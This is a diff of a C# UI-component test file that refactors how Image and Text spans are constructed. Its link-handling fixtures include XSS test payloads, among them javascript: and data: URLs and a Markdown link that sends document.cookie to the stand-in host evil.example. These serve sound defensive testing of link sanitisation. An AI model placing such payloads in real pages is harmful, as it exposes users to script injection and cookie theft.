@@ -223,7 +223,7 @@ public class ComponentParityFixtureTests
         ("pressable-through-wrappers", Stack(Space.S2,
             new Pressable(new InView(LiftCard(), _ => { }), () => { }),
             new Pressable(new AdaptiveNode(LiftCard(), medium: LiftCard()), () => { }),
-            new Pressable(new Image("/light.png", 40, 40, label: "logo") { DarkSource = "/dark.png" }, () => { })),
+            new Pressable(new Image("/light.png", 40, 40, label: "logo", darkSource: "/dark.png"), () => { })),
             NoPresses),
         // A value that moves (#1559): the child built for the value the node appears at, in a wrapper that
         // draws no box, and a control around it reads the fill and the cap of what it built.
@@ -555,18 +555,15 @@ public class ComponentParityFixtureTests
             new Link("javascript:alert(1)", new Text("script", TypeRole.BodyM, Theme.TextPrimary)),
             new Link(" JaVa\tScRiPt:alert(1)", new Text("folded", TypeRole.BodyM, Theme.TextPrimary)),
             new Link("mailto:team@example.com", new Text("mail", TypeRole.BodyM, Theme.TextPrimary)),
-            new Text("", TypeRole.BodyM, Theme.TextPrimary)
-            {
-                Spans =
-                [
+            new Text("", TypeRole.BodyM, Theme.TextPrimary,
+                spans: [
                     new TextRun("data") { Destination = "data:text/html,<script>alert(1)</script>" },
                     new TextRun("vb") { Destination = "VBSCRIPT:msgbox" },
                     new TextRun("call") { Destination = "tel:+351210000000" },
                     new TextRun("web") { Destination = "HTTPS://example.com" },
                     new TextRun("here") { Destination = "#top" },
                     new TextRun("next") { Destination = "docs/next?page=2" },
-                ],
-            },
+                ]),
             new Markdown("[click](javascript:location='//evil.example/?'+document.cookie) and [docs](https://example.com/docs)")),
             NoPresses),
 
@@ -576,18 +573,15 @@ public class ComponentParityFixtureTests
         ("links-in-portuguese", Stack(Space.S2,
             new Link("/", new Text("home", TypeRole.BodyM, Theme.TextPrimary)),
             new Link("//cdn.example.com/x", new Text("cdn", TypeRole.BodyM, Theme.TextPrimary)),
-            new Text("", TypeRole.BodyM, Theme.TextPrimary)
-            {
-                Spans =
-                [
+            new Text("", TypeRole.BodyM, Theme.TextPrimary,
+                spans: [
                     new TextRun("Read the "),
                     new TextRun("terms") { Destination = "/terms" },
                     new TextRun(", the "),
                     new TextRun("docs") { Destination = "https://example.com/docs" },
                     new TextRun(" and the "),
                     new TextRun("cdn") { Destination = "//cdn.example.com/x" },
-                ],
-            }), NoPresses),
+                ])), NoPresses),
 
         // A ZERO WEIGHT (#680): the server raised it to 1 while the twin wrote the zero, so the two
         // disagreed about whether the item grows. At a basis it keeps the basis; without one it
